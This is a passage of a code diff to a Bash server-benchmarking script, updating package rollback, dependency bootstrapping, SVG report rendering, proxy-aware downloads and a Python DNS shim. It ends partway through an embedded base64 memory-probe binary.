+            if ((${#safe_rpm[@]} > 0)) && LC_ALL=C $sudo_cmd rpm -e --test "${safe_rpm[@]}" >/dev/null 2>&1; then
+                case "$SDP_PKG_MGR" in
+                    dnf)    $sudo_cmd dnf remove -y -q --setopt=clean_requirements_on_remove=False "${safe_rpm[@]}" >/dev/null 2>&1 || true ;;
+                    yum)    $sudo_cmd yum remove -y -q "${safe_rpm[@]}" >/dev/null 2>&1 || true ;;
+                    zypper) $sudo_cmd zypper --non-interactive rm "${safe_rpm[@]}" >/dev/null 2>&1 || true ;;
+                esac
+            elif ((${#safe_rpm[@]} > 0)); then
+                kept_rpm+=("${safe_rpm[@]}")
+            fi
+            _notify_retained_rollback_pkgs "${kept_rpm[*]}" "${ext_rpm[*]}"
+            ;;
         apk)
-            $sudo_cmd apk del -q "${rm_pkgs[@]}" >/dev/null 2>&1 || true ;;
+            local -a sim_apk=() safe_apk=() kept_apk=() ext_apk=()
+            local -A ext_a_seen=()
+            local a_out="" a_bad=0 r
+            a_out=$(LC_ALL=C $sudo_cmd apk del --simulate "${rm_pkgs[@]}" 2>/dev/null || true)
+            mapfile -t sim_apk < <(awk '/Deleting / {for(i=1;i<=NF;i++) if($i=="Deleting" && i<NF){print $(i+1); break}}' <<<"$a_out")
+            for r in "${sim_apk[@]}"; do
+                if [[ -n "$r" && -z "${owned_set[$r]:-}" ]]; then
+                    a_bad=1
+                    [[ -z "${ext_a_seen[$r]:-}" ]] && { ext_a_seen["$r"]=1; ext_apk+=("$r"); }
+                fi
+            done
+            if ((a_bad == 0)); then
+                $sudo_cmd apk del -q "${rm_pkgs[@]}" >/dev/null 2>&1 || true
+            else
+                for p in "${rm_pkgs[@]}"; do
+                    local p_out="" p_bad=0
+                    p_out=$(LC_ALL=C $sudo_cmd apk del --simulate "$p" 2>/dev/null || true)
+                    while IFS= read -r r; do
+                        [[ -n "$r" && -z "${owned_set[$r]:-}" ]] && { p_bad=1; break; }
+                    done < <(awk '/Deleting / {for(i=1;i<=NF;i++) if($i=="Deleting" && i<NF){print $(i+1); break}}' <<<"$p_out")
+                    ((p_bad == 1)) && kept_apk+=("$p") || safe_apk+=("$p")
+                done
+                ((${#safe_apk[@]} > 0)) && { $sudo_cmd apk del -q "${safe_apk[@]}" >/dev/null 2>&1 || true; }
+                _notify_retained_rollback_pkgs "${kept_apk[*]}" "${ext_apk[*]}"
+            fi
+            ;;
         pacman)
-            $sudo_cmd pacman -Rns --noconfirm "${rm_pkgs[@]}" >/dev/null 2>&1 || true ;;
-        zypper)
-            $sudo_cmd zypper --non-interactive rm -u "${rm_pkgs[@]}" >/dev/null 2>&1 || true ;;
+            $sudo_cmd pacman -Rs --noconfirm "${rm_pkgs[@]}" >/dev/null 2>&1 || \
+                _notify_retained_rollback_pkgs "${rm_pkgs[*]}" "" ;;
     esac
     SDP_TEMP_PKGS=()
-    SDP_PRE_PKGS=""
 }
 
 ensure_dependencies() {
     # Step 1: Zero-host-pollution ephemeral runtime bootstrap into $BIN_ROOT
-    bootstrap_ephemeral_ca_bundle || true
-    command -v curl >/dev/null 2>&1 || resolve_ephemeral_curl_bin || true
+    local need_net_ops=1
+    if [[ $RUN_MOD_IP -eq 0 && $RUN_MOD_NET -eq 0 && $SKIP_GB5 -eq 1 && $UPLOAD_IMG -eq 0 && $UPLOAD_PASTE -eq 0 && $UPLOAD_GIST -eq 0 ]] && \
+       { [[ $SKIP_FIO -eq 1 ]] || command -v fio >/dev/null 2>&1; }; then
+        need_net_ops=0
+    fi
+    if ((need_net_ops == 1)); then
+        bootstrap_ephemeral_ca_bundle || true
+        command -v curl >/dev/null 2>&1 || resolve_ephemeral_curl_bin || true
+    fi
     command -v jq >/dev/null 2>&1   || resolve_ephemeral_jq_bin || true
     if [[ $RUN_MOD_IP -eq 1 ]]; then
         command -v dig >/dev/null 2>&1 || install_ephemeral_dig_shim || true
@@ -2110,8 +2845,13 @@ ensure_dependencies() {
     if [[ $RUN_MOD_IP -eq 1 ]] && ! command -v dig >/dev/null 2>&1; then
         need_dig=1
     fi
-    if [[ $RUN_MOD_NET -eq 1 ]] && ! command -v ping >/dev/null 2>&1; then
-        need_ping=1
+    if [[ $RUN_MOD_NET -eq 1 ]]; then
+        if ! command -v ping >/dev/null 2>&1; then
+            need_ping=1
+        elif [[ -L "$(command -v ping)" && "$(readlink "$(command -v ping)" 2>/dev/null)" == *busybox* ]]; then
+            # Alpine BusyBox ping lacks -M do (PMTU DF) and fractional -i
+            need_ping=1
+        fi
     fi
 
     if ((need_curl + need_jq + need_tar + need_gzip + need_ca + need_dig + need_ping == 0)); then
@@ -2152,13 +2892,7 @@ ensure_dependencies() {
 
     if [[ -n "$mgr" ]]; then
         SDP_PKG_MGR="$mgr"
-        SDP_PRE_PKGS=$(_snapshot_installed_pkgs "$mgr")
         if [[ "$mgr" == "apt" ]]; then
-            local existing_lists=0
-            if [[ -d /var/lib/apt/lists ]]; then
-                existing_lists=$(find /var/lib/apt/lists -maxdepth 1 -type f 2>/dev/null | wc -l | tr -d ' ')
-            fi
-            ((existing_lists == 0)) && APT_LISTS_WAS_EMPTY=1
             DEBIAN_FRONTEND=noninteractive $sudo_cmd apt-get update -qq >/dev/null 2>&1 || true
         elif [[ "$mgr" == "pacman" ]]; then
             $sudo_cmd pacman -Sy --noconfirm >/dev/null 2>&1 || true
@@ -2204,8 +2938,22 @@ ensure_dependencies() {
 # ==============================================================================
 # Zero-Dependency ANSI-to-SVG Renderer & Multi-Host Lossless PNG Uploader
 # ==============================================================================
+svg_output_target_path() {
+    local suffix="$1"
+    local svg_ext="${OUTPUT_FILE##*.}"
+    local svg_base="${OUTPUT_FILE%.*}"
+    printf '%s_%s.%s\n' "$svg_base" "$suffix" "$svg_ext"
+}
+
 render_report_svg() {
-    local win_title="$1" out_svg="$2"
+    local win_title="$1" out_svg="$2" excl="${3:-0}"
+    if ((excl == 1)); then
+        if [[ -e "$out_svg" || -L "$out_svg" ]] || ! ( set -o noclobber; render_report_svg "$win_title" "$out_svg" 0 ) 2>/dev/null; then
+            echo -e "${Font_Red}${Font_B}${L[err_out_exists]}${Font_Suffix}" >&2
+            return 10
+        fi
+        return 0
+    fi
     LC_ALL=C awk -v TITLE="$win_title" '
     BEGIN {
         for (i = 1; i < 256; i++) {
@@ -2223,29 +2971,42 @@ render_report_svg() {
         n_lines = 0
         clip_id = 0
     }
-    function xml_esc(s,   r) {
-        r = s
-        gsub(/&/, "\\&amp;", r)
-        gsub(/</, "\\&lt;", r)
-        gsub(/>/, "\\&gt;", r)
-        gsub(/"/, "\\&quot;", r)
+    function xml_esc(s,   i, n, b, r, ch) {
+        r = ""
+        n = length(s)
+        for (i = 1; i <= n; i++) {
+            ch = substr(s, i, 1)
+            b = ord[ch] + 0
+            if ((b < 32 && b != 9 && b != 10 && b != 13) || b == 127) continue
+            if (ch == "&") r = r "&amp;"
+            else if (ch == "<") r = r "&lt;"
+            else if (ch == ">") r = r "&gt;"
+            else if (ch == "\"") r = r "&quot;"
+            else r = r ch
+        }
         return r
     }
-    function char_step(s, idx, slen,   b1, b2, b3) {
+    function char_step(s, idx, slen,   b1, b2, b3, b4) {
+        STEP_BAD = 0
         b1 = ord[substr(s, idx, 1)] + 0
-        if (b1 < 32 || b1 == 127) { STEP_LEN = 1; STEP_W = (b1 == 9 ? 1 : 0); return }
+        if (b1 < 32 || b1 == 127) { STEP_LEN = 1; STEP_W = (b1 == 9 ? 1 : 0); STEP_BAD = (b1 != 9); return }
         if (b1 < 128) { STEP_LEN = 1; STEP_W = 1; return }
-        if (b1 >= 192 && b1 < 224) {
-            STEP_LEN = (idx + 1 <= slen ? 2 : 1)
-            b2 = (STEP_LEN == 2 ? ord[substr(s, idx + 1, 1)] + 0 : 0)
+        if (b1 >= 194 && b1 < 224) {
+            if (idx + 1 > slen) { STEP_LEN = 1; STEP_W = 1; STEP_BAD = 1; return }
+            b2 = ord[substr(s, idx + 1, 1)] + 0
+            if (b2 < 128 || b2 >= 192) { STEP_LEN = 1; STEP_W = 1; STEP_BAD = 1; return }
+            STEP_LEN = 2
             STEP_W = (b1 == 204 || (b1 == 205 && b2 < 176)) ? 0 : 1
             return
         }
         if (b1 >= 224 && b1 < 240) {
-            if (idx + 2 > slen) { STEP_LEN = 1; STEP_W = 1; return }
-            STEP_LEN = 3
+            if (idx + 2 > slen) { STEP_LEN = 1; STEP_W = 1; STEP_BAD = 1; return }
             b2 = ord[substr(s, idx + 1, 1)] + 0
             b3 = ord[substr(s, idx + 2, 1)] + 0
+            if (b2 < 128 || b2 >= 192 || b3 < 128 || b3 >= 192 || (b1 == 224 && b2 < 160) || (b1 == 237 && b2 >= 160)) {
+                STEP_LEN = 1; STEP_W = 1; STEP_BAD = 1; return
+            }
+            STEP_LEN = 3
             if ((b1 == 226 && b2 == 128 && b3 >= 139 && b3 <= 143) ||
                 (b1 == 239 && b2 == 184 && b3 <= 143) ||
                 (b1 == 239 && b2 == 187 && b3 == 191)) { STEP_W = 0; return }
@@ -2265,11 +3026,19 @@ render_report_svg() {
             }
             STEP_W = 1; return
         }
-        if (b1 >= 240) {
-            STEP_LEN = (idx + 3 <= slen ? 4 : 1)
+        if (b1 >= 240 && b1 <= 244) {
+            if (idx + 3 > slen) { STEP_LEN = 1; STEP_W = 1; STEP_BAD = 1; return }
+            b2 = ord[substr(s, idx + 1, 1)] + 0
+            b3 = ord[substr(s, idx + 2, 1)] + 0
+            b4 = ord[substr(s, idx + 3, 1)] + 0
+            if (b2 < 128 || b2 >= 192 || b3 < 128 || b3 >= 192 || b4 < 128 || b4 >= 192 ||
+                (b1 == 240 && b2 < 144) || (b1 == 244 && b2 >= 144)) {
+                STEP_LEN = 1; STEP_W = 1; STEP_BAD = 1; return
+            }
+            STEP_LEN = 4
             STEP_W = 2; return
         }
-        STEP_LEN = 1; STEP_W = 1
+        STEP_LEN = 1; STEP_W = 1; STEP_BAD = 1
     }
     function line_cols(s,   slen, idx, col, b1, j, ch) {
         slen = length(s)
@@ -2405,9 +3174,13 @@ render_report_svg() {
                 char_step(s, idx, slen)
                 blen = STEP_LEN
                 cw = STEP_W
+                if (STEP_BAD && cw == 0) {
+                    idx += blen
+                    continue
+                }
 
                 n_ch++
-                c_ch[n_ch] = substr(s, idx, blen)
+                c_ch[n_ch] = STEP_BAD ? "?" : substr(s, idx, blen)
                 c_col[n_ch] = col
                 c_w[n_ch] = cw
                 c_fg[n_ch] = fg
@@ -2575,9 +3348,40 @@ render_report_svg() {
                 }
             }
 
+            has_hl_arrow = 0
+            for (q = 1; q < n_ch; q++) {
+                if (c_col[q] >= 16 && c_ch[q] == "-" && c_ch[q + 1] == ">" && c_fg[q] == "#fbbf24") {
+                    has_hl_arrow = 1
+                    break
+                }
+            }
+
             k = 1
             while (k <= n_ch) {
                 if (c_bg[k] != "" || c_i[k] != 0 || c_ch[k] == " ") { k++; continue }
+                if (has_hl_arrow && c_col[k] >= 16) {
+                    sc = c_col[k]
+                    printf "<text x=\"%.1f\" y=\"%.1f\" font-family=\"%s\" font-size=\"14\" xml:space=\"preserve\">", \
+                        base_x + sc * CELL_W, text_y, FF
+                    while (k <= n_ch && c_bg[k] == "" && c_i[k] == 0) {
+                        if (c_ch[k] == " " && (k + 1 > n_ch || c_ch[k + 1] == " ")) break
+                        sfg = (c_d[k] ? "#64748b" : (c_fg[k] != "" ? c_fg[k] : "#e2e8f0"))
+                        sb_fl = c_b[k]
+                        sd_fl = c_d[k]
+                        stok = ""
+                        while (k <= n_ch && c_bg[k] == "" && c_i[k] == 0) {
+                            if (c_ch[k] == " " && (k + 1 > n_ch || c_ch[k + 1] == " ")) break
+                            nfg = (c_d[k] ? "#64748b" : (c_fg[k] != "" ? c_fg[k] : "#e2e8f0"))
+                            if (c_ch[k] != " " && (nfg != sfg || c_b[k] != sb_fl || c_d[k] != sd_fl)) break
+                            stok = stok c_ch[k]
+                            k++
+                        }
+                        sw_attr = (sb_fl ? " font-weight=\"700\"" : "")
+                        printf "<tspan fill=\"%s\"%s>%s</tspan>", sfg, sw_attr, xml_esc(stok)
+                    }
+                    printf "</text>\n"
+                    continue
+                }
                 ts = k
                 orig_fg = c_fg[k]
                 tb = c_b[k]; td = c_d[k]
@@ -2652,14 +3456,7 @@ upload_report_image() {
     fi
 
     _img_curl() {
-        local out=""
-        if ((${#net_args[@]} > 0)); then
-            out=$(curl -q -A "$UA_CHROME" "${net_args[@]}" "$@" 2>/dev/null || true)
-        fi
-        if [[ -z "$out" ]]; then
-            out=$(curl -q -A "$UA_CHROME" "$@" 2>/dev/null || true)
-        fi
-        printf '%s' "$out"
+        curl -q -A "$UA_CHROME" "${net_args[@]}" "$@" 2>/dev/null || true
     }
 
     local pv_resp pv_id="" pv_url="" pv_del=""
@@ -2675,12 +3472,7 @@ upload_report_image() {
         local enc_url wsrv_url png_hdr=""
         enc_url=$(jq -rn --arg u "$pv_url" '$u|@uri' 2>/dev/null || true)
         wsrv_url="https://wsrv.nl/?url=${enc_url}&output=png"
-        if ((${#net_args[@]} > 0)); then
-            curl -q -A "$UA_CHROME" "${net_args[@]}" -fsS --max-time 22 "$wsrv_url" -o "$png_path" 2>/dev/null || true
-        fi
-        if [[ ! -s "$png_path" ]]; then
-            curl -q -A "$UA_CHROME" -fsS --max-time 22 "$wsrv_url" -o "$png_path" 2>/dev/null || true
-        fi
+        curl -q -A "$UA_CHROME" "${net_args[@]}" -fsS --max-time 22 "$wsrv_url" -o "$png_path" 2>/dev/null || true
         if [[ -s "$png_path" ]]; then
             png_hdr=$(od -An -N4 -tx1 "$png_path" 2>/dev/null | tr -d ' \n' || true)
             [[ "$png_hdr" == "89504e47" ]] && png_ok=1
@@ -2716,7 +3508,7 @@ upload_report_image() {
 
     if [[ "$img_url" =~ ^https://[^[:space:]]+$ ]]; then
         if [[ -n "$pv_id" && -n "$pv_del" ]]; then
-            curl -q -A "$UA_CHROME" -fsS --max-time 8 -X DELETE -H "Authorization: Bearer ${pv_del}" \
+            curl -q -A "$UA_CHROME" "${net_args[@]}" -fsS --max-time 8 -X DELETE -H "Authorization: Bearer ${pv_del}" \
                 "${pv_api}/${pv_id}" >/dev/null 2>&1 || true
         fi
     elif [[ "$pv_url" =~ ^https://[^[:space:]]+$ ]]; then
@@ -2748,14 +3540,7 @@ upload_markdown_paste() {
 
     _paste_curl() {
         local ua="$1"; shift
-        local out=""
-        if ((${#net_args[@]} > 0)); then
-            out=$(curl -q -A "$ua" "${net_args[@]}" "$@" 2>/dev/null || true)
-        fi
-        if [[ -z "$out" ]]; then
-            out=$(curl -q -A "$ua" "$@" 2>/dev/null || true)
-        fi
-        printf '%s' "$out"
+        curl -q -A "$ua" "${net_args[@]}" "$@" 2>/dev/null || true
     }
 
     # 1. Primary: pastes.dev (VS Code Monaco dark UI + 1-click Copy + Raw endpoint)
@@ -2833,7 +3618,7 @@ PREFETCH_BINS_PID=""
 SDP_CA_BUNDLE=""
 
 init_ephemeral_workspace() {
-    local live_avail_kb=0 tmp_fs="" tmp_free_kb=0
+    local live_avail_kb=-1 tmp_fs="" tmp_free_kb=0
     IFS='|' read -r _ live_avail_kb _ _ <<<"$(read_live_mem_kb)"
     if [[ -d /tmp ]]; then
         read -r _ tmp_fs tmp_free_kb _ < <(df -PTk /tmp 2>/dev/null | awk 'NR==2 {print $1, $2, $5, $7}')
@@ -2843,7 +3628,7 @@ init_ephemeral_workspace() {
     # On low-RAM hosts (<2 GiB available) where /tmp is tmpfs/ramfs (or /tmp has <1 GiB free),
     # place WORK_ROOT on real disk (/var/tmp or $ORIG_HOME) so ~280 MB of extracted tools never eat physical RAM.
     WORK_ROOT=""
-    if [[ "$tmp_fs" =~ ^(tmpfs|ramfs|devtmpfs)$ ]] && (( (live_avail_kb > 0 && live_avail_kb < 2097152) || tmp_free_kb < 1048576 )); then
+    if [[ "$tmp_fs" =~ ^(tmpfs|ramfs|devtmpfs)$ ]] && (( (live_avail_kb >= 0 && live_avail_kb < 2097152) || tmp_free_kb < 1048576 )); then
         local d_cand d_fs d_kb
         for d_cand in "/var/tmp" "${ORIG_HOME:-}"; do
             [[ -n "$d_cand" && -d "$d_cand" && -w "$d_cand" ]] || continue
@@ -2901,25 +3686,43 @@ _bootstrap_raw_fetch() {
     if command -v curl >/dev/null 2>&1; then
         local -a c_extra=()
         ((allow_insec == 1)) && c_extra+=(-k)
+        if [[ -n "$RAW_PROXY" ]]; then
+            [[ -n "$USE_NIC" ]] && c_extra+=(--interface "$USE_NIC")
+            c_extra+=(-x "$PROXY_REMOTE")
+        elif [[ -n "$USE_NIC" ]]; then
+            c_extra+=(--noproxy '*' --interface "$USE_NIC")
+        fi
         if curl -q -A "$UA_CHROME" "${c_extra[@]}" -fsSL --connect-timeout 6 --max-time "$max_t" "$url" -o "$dest" 2>/dev/null && [[ -s "$dest" ]]; then
             return 0
         fi
+        # Do not fall through to unproxied/unbound wget/python if user mandated -i or -x
+        [[ -n "$RAW_PROXY" || -n "$USE_NIC" ]] && { rm -f "$dest" 2>/dev/null || true; return 1; }
     fi
     if command -v wget >/dev/null 2>&1; then
         local -a w_extra=()
         ((allow_insec == 1)) && w_extra+=(--no-check-certificate)
-        if wget -q "${w_extra[@]}" -U "$UA_CHROME" -T "$max_t" -O "$dest" "$url" 2>/dev/null && [[ -s "$dest" ]] || \
-           wget -q -O "$dest" "$url" 2>/dev/null && [[ -s "$dest" ]]; then
-            return 0
+        [[ -n "$USE_NIC" ]] && is_valid_ipv4 "$USE_NIC" && w_extra+=(--bind-address="$USE_NIC")
+        if [[ -n "$RAW_PROXY" && $PROXY_IS_SOCKS -eq 0 ]]; then
+            if https_proxy="$PROXY_REMOTE" http_proxy="$PROXY_REMOTE" wget -q "${w_extra[@]}" -U "$UA_CHROME" -T "$max_t" -O "$dest" "$url" 2>/dev/null && [[ -s "$dest" ]]; then
+                return 0
+            fi
+        elif [[ -z "$RAW_PROXY" ]]; then
+            if wget -q "${w_extra[@]}" -U "$UA_CHROME" -T "$max_t" -O "$dest" "$url" 2>/dev/null && [[ -s "$dest" ]]; then
+                return 0
+            fi
         fi
     fi
-    if command -v python3 >/dev/null 2>&1; then
-        if python3 -B - "$url" "$dest" "$max_t" "$UA_CHROME" "$allow_insec" 2>/dev/null <<'PY' && [[ -s "$dest" ]]; then
+    if command -v python3 >/dev/null 2>&1 && [[ -z "$USE_NIC" ]] && { [[ -z "$RAW_PROXY" ]] || [[ $PROXY_IS_SOCKS -eq 0 ]]; }; then
+        if python3 -B - "$url" "$dest" "$max_t" "$UA_CHROME" "$allow_insec" "$PROXY_REMOTE" 2>/dev/null <<'PY' && [[ -s "$dest" ]]; then
 import ssl, sys, urllib.request
-url, dest, t, ua, insec = sys.argv[1], sys.argv[2], int(sys.argv[3]), sys.argv[4], int(sys.argv[5])
+url, dest, t, ua, insec, px = sys.argv[1], sys.argv[2], int(sys.argv[3]), sys.argv[4], int(sys.argv[5]), sys.argv[6]
 ctx = ssl._create_unverified_context() if insec else ssl.create_default_context()
+handlers = [urllib.request.HTTPSHandler(context=ctx)]
+if px:
+    handlers.append(urllib.request.ProxyHandler({"http": px, "https": px}))
+opener = urllib.request.build_opener(*handlers)
 req = urllib.request.Request(url, headers={"User-Agent": ua})
-with urllib.request.urlopen(req, timeout=t, context=ctx) as r, open(dest, "wb") as f:
+with opener.open(req, timeout=t) as r, open(dest, "wb") as f:
     f.write(r.read())
 PY
             return 0
@@ -2944,9 +3747,14 @@ bootstrap_ephemeral_ca_bundle() {
         fi
     done
     local eph_ca="$WORK_ROOT/cacert.pem"
-    if _bootstrap_raw_fetch "${REPO_DEPS_MIRROR_BASE}/cacert.pem" "$eph_ca" 20 1 || \
+    # Try verified TLS first (e.g. hashed /etc/ssl/certs or Python built-in cert store), fallback only on stripped bare rootfs
+    if _bootstrap_raw_fetch "${REPO_DEPS_MIRROR_BASE}/cacert.pem" "$eph_ca" 20 0 || \
+       _bootstrap_raw_fetch "https://curl.se/ca/cacert.pem" "$eph_ca" 25 0 || \
+       _bootstrap_raw_fetch "${REPO_DEPS_MIRROR_BASE}/cacert.pem" "$eph_ca" 20 1 || \
        _bootstrap_raw_fetch "https://curl.se/ca/cacert.pem" "$eph_ca" 25 1; then
-        if grep -q "BEGIN CERTIFICATE" "$eph_ca" 2>/dev/null; then
+        local cert_cnt=0
+        cert_cnt=$(grep -c "BEGIN CERTIFICATE" "$eph_ca" 2>/dev/null || echo 0)
+        if ((cert_cnt >= 50)) && grep -q "ISRG Root X1" "$eph_ca" 2>/dev/null; then
             SDP_CA_BUNDLE="$eph_ca"
             export CURL_CA_BUNDLE="$eph_ca"
             export SSL_CERT_FILE="$eph_ca"
@@ -3135,7 +3943,8 @@ def query_once(server, qname, qtype, timeout_s):
     return None
 
 def main():
-    ns, qname, qtype_s, timeout_s, tries = None, None, "A", 2.0, 1
+    ns, qnames, qtype_s, timeout_s, tries = None, [], "A", 2.0, 1
+    want_comments, want_short = False, False
     for arg in sys.argv[1:]:
         if arg.startswith("@"):
             ns = arg[1:]
@@ -3145,67 +3954,87 @@ def main():
         elif arg.startswith("+tries="):
             try: tries = max(1, int(arg.split("=", 1)[1]))
             except Exception: pass
+        elif arg == "+comments":
+            want_comments = True
+        elif arg == "+short":
+            want_short = True
         elif arg.startswith("+") or arg.startswith("-"):
             continue
         elif arg.upper() in QTYPES:
             qtype_s = arg.upper()
-        elif qname is None:
-            qname = arg
-    if not qname:
+        else:
+            qnames.append(arg)
+    if not qnames:
         return 0
     qtype = QTYPES.get(qtype_s, 1)
-    resp = None
-    for srv in get_resolvers(ns):
-        for _ in range(tries):
-            try:
-                resp = query_once(srv, qname, qtype, timeout_s)
-            except Exception:
-                resp = None
+    rcodes = {0: "NOERROR", 1: "FORMERR", 2: "SERVFAIL", 3: "NXDOMAIN", 4: "NOTIMP", 5: "REFUSED"}
+    resolvers = get_resolvers(ns)
+    any_resp = False
+    for qname in qnames:
+        resp = None
+        for srv in resolvers:
+            for _ in range(tries):
+                try:
+                    resp = query_once(srv, qname, qtype, timeout_s)
+                except Exception:
+                    resp = None
+                if resp:
+                    break
             if resp:
                 break
-        if resp:
-            break
-    if not resp or len(resp) < 12:
-        return 0
-    _, flags, qd, an, _, _ = struct.unpack("!HHHHHH", resp[:12])
-    if (flags & 0x000F) != 0 or an == 0:
-        return 0
-    off = 12
-    for _ in range(qd):
-        _, off = dec_name(resp, off)
-        off += 4
-    for _ in range(an):
-        if off >= len(resp):
-            break
-        _, off = dec_name(resp, off)
-        if off + 10 > len(resp):
-            break
-        rtype, _, _, rdlen = struct.unpack("!HHIH", resp[off:off + 10])
-        off += 10
-        rdata = resp[off:off + rdlen]
-        r_off = off
-        off += rdlen
-        if rtype != qtype:
+        if not resp or len(resp) < 12:
             continue
-        if rtype == 1 and len(rdata) == 4:
-            print(socket.inet_ntop(socket.AF_INET, rdata))
-        elif rtype == 28 and len(rdata) == 16:
-            print(socket.inet_ntop(socket.AF_INET6, rdata))
-        elif rtype == 15 and len(rdata) >= 3:
-            pref = struct.unpack("!H", rdata[:2])[0]
-            mx_h, _ = dec_name(resp, r_off + 2)
-            print(f"{pref} {mx_h}")
-        elif rtype in (2, 5, 12):
-            nm, _ = dec_name(resp, r_off)
-            print(nm)
-        elif rtype == 16:
-            p, parts = 0, []
-            while p < len(rdata):
-                tl = rdata[p]; p += 1
-                parts.append(rdata[p:p + tl].decode("utf-8", "replace"))
-                p += tl
-            print('"' + "".join(parts) + '"')
-    return 0
+        any_resp = True
+        rid, flags, qd, an, _, _ = struct.unpack("!HHHHHH", resp[:12])
+        rcode = flags & 0x000F
+        if want_comments and not want_short:
+            rstr = rcodes.get(rcode, f"RCODE{rcode}")
+            print(f";; ->>HEADER<<- opcode: QUERY, status: {rstr}, id: {rid}")
+        if rcode != 0 or an == 0:
+            continue
+        off = 12
+        for _ in range(qd):
+            _, off = dec_name(resp, off)
+            off += 4
+        q_lbl = qname.rstrip(".") + "."
+        for _ in range(an):
+            if off >= len(resp):
+                break
+            an_nm, off = dec_name(resp, off)
+            if off + 10 > len(resp):
+                break
+            rtype, _, ttl, rdlen = struct.unpack("!HHIH", resp[off:off + 10])
+            off += 10
+            rdata = resp[off:off + rdlen]
+            r_off = off
+            off += rdlen
+            if rtype != qtype:
+                continue
+            val = None
+            if rtype == 1 and len(rdata) == 4:
+                val = socket.inet_ntop(socket.AF_INET, rdata)
+            elif rtype == 28 and len(rdata) == 16:
+                val = socket.inet_ntop(socket.AF_INET6, rdata)
+            elif rtype == 15 and len(rdata) >= 3:
+                pref = struct.unpack("!H", rdata[:2])[0]
+                mx_h, _ = dec_name(resp, r_off + 2)
+                val = f"{pref} {mx_h}"
+            elif rtype in (2, 5, 12):
+                nm, _ = dec_name(resp, r_off)
+                val = nm
+            elif rtype == 16:
+                p, parts = 0, []
+                while p < len(rdata):
+                    tl = rdata[p]; p += 1
+                    parts.append(rdata[p:p + tl].decode("utf-8", "replace"))
+                    p += tl
+                val = '"' + "".join(parts) + '"'
+            if val is not None:
+                if want_comments and not want_short:
+                    print(f"{an_nm or q_lbl}\t{ttl}\tIN\t{qtype_s}\t{val}")
+                else:
+                    print(val)
+    return 0 if any_resp else 9
 
 if __name__ == "__main__":
     sys.exit(main())
@@ -3253,8 +4082,7 @@ _fetch_single_url() {
             -fsSL --connect-timeout 6 --max-time "$max_t" "${r_args[@]}" "$url" -o "$tmp_dl" 2>/dev/null && [[ -s "$tmp_dl" ]]; then
             ok=1
         fi
-    fi
-    if [[ $ok -eq 0 ]]; then
+    else
         if curl -q -A "$UA_CHROME" -fsSL --connect-timeout 6 --max-time "$max_t" "${r_args[@]}" "$url" -o "$tmp_dl" 2>/dev/null && [[ -s "$tmp_dl" ]]; then
             ok=1
         fi
@@ -3538,9 +4366,10 @@ resolve_gb5_bin() {
 # while early hardware/system inspection runs, eliminating serial download stalls.
 prefetch_runtime_bins_async() {
     [[ "$(uname -s)" == "Linux" ]] || return 0
-    local live_av=0 live_sw=0
+    local live_av=-1 live_sw=0
     IFS='|' read -r _ live_av _ live_sw <<<"$(read_live_mem_kb)"
-    local headroom_kb=$((live_av + live_sw))
+    local eff_av=$((live_av >= 0 ? live_av : 0))
+    local headroom_kb=$((eff_av + live_sw))
     (
         if [[ $RUN_MOD_HW -eq 1 ]]; then
             [[ $SKIP_FIO -eq 0 ]] && ! command -v fio >/dev/null 2>&1 && resolve_fio_bin >/dev/null 2>&1 &
@@ -3567,63 +4396,1679 @@ prefetch_runtime_bins_async() {
 #           FIO Multi-Block Disk I/O & Geekbench 5 CPU Benchmark
 # ==============================================================================
 
-HW_MOD_VERSION="v2026.12.25"
+HW_MOD_VERSION="v2026.12.28"
 
 # Embedded freestanding Linux x86_64 DRAM + Cache Ladder + Wakeup Jitter probe (tools/memprobe_tiny_x86_64.c)
 MEMPROBE_X86_64_GZ_B64='
-H4sIAAAAAAACA+1bfWxb1RV/L3ZSpw19bimlQKHZ9sYaaar8WLURrUBe6qBz6XUXROimLoC6sIhM
-EZVShxSU0XRuwVfW0wL7UATTBJqQqkqI/IEiJ6WtHbdpGmBz06aEVdAAAeyGFENpkn5Q79z7/Bw7
-TfpFYNPkG/ndj9z7fr97f/eed86Ls6WC3psny5KV8qS7JVFzlol6Waq9zJXugm13Sna82iWb6GuX
-MlNZVl6curWVS04z49X8jLqFZ+V/u1nKyjPHCTyLj6ssKy9ONVu5Ne7+j72PFkhXnpxSLuVSLuVS
-LuVSLuVSLuVSLuVSLuXS/0+CwCoVDK/qAN9wIjYfW2prVyjLtolfKssk/Zf6Ov1BverBB2DrZ06M
-vn1J+ekmCKxzwPZ+7+NKR54B0ZYzhU012mjGyFqr4Iu5wKCvSuDrlkHZEwLjx5Ae9MQHYFQkgNWr
-fmAjcFdijiQ13Ux239B835bOJ3/2dwh/tAjY+xAesRHt9MitcMCt+lvwrrv4m4A9eHGIzk28s971
-fWyo0A4GCzHXkuRAKImpy8Ynkk9YDxgtSUWSKDsNd13AQlO+NlqhjV16HBitfBBsPcuHKM/8A5sJ
-2+fZPqZsewHLsD2kbHuON3bd+l79L577quKH2pgWIp3r17/yCv+QoJmvXw97h//6p02v37rh64yF
-oiwO4XgR1eLA+iD84U2g9RE2QMKjtxBtgLITRHmtH9ghYFX7JdC+APkCYW+S8cOUVe93EHbYo73J
-i05qLJV5YQm2gdxNGN3n4N20sIct3cerTsKq9i0BX8gOpYMNz1CjWYXgMHLYKwsiF3CVgon333hh
-87qVC3FhSNfOB80f0pkq7KR19SpIfS/8nNrq1UrcH8BOaAczhb+KorKsDMf3gi9sx+1RTHHZWARY
-+ZCY3vrYWmOpk2q9WMQ9Uj4Bpe82RImvRxakUZq6KpML2KrUSghau4aWnCByCBXb8tM9tzfNJb4L
-Zcr2KpQUArh9OmVrxiQoDc+ryuNzV14LUZbApQ7hrgalok/rh/EvgLnVVgvMeCBZoY3qXbzK96F4
-QUTraIpC+EQetVGkgfs8Y4qttcrnIWAxXCNlY2/W3M38lLLRhZ/NTlwFGbUprlWO/BM/B6D0UMOH
-WAifUp6uUp3Etx/ljeJdYrXKpvcc+Jv9eO/uWuUocuGLYTHhLGjJQdh6xpr/1zh/L86fsliXmDgb
-NxdAzPcgKO7J+bal5luh9eudYq5ZqzxynbKMH0CJ+M6WeXXKPgV2Eti7p+AVcUu+xE7cSvdp7gHs
-042ce6eSg5JDKXJPdOKUusxx1ap/Oj4vwdZzSezQpIPv3Bbl2Z1FkhTkr/qgNALKvREIDy3Cs41H
-krD9JHyygIQ/s4/cXqENBz+1hFby4w+fTyb1N7jV0PfwV5P6bv6O71JHn7JPuNUIpayGaTKeKPTg
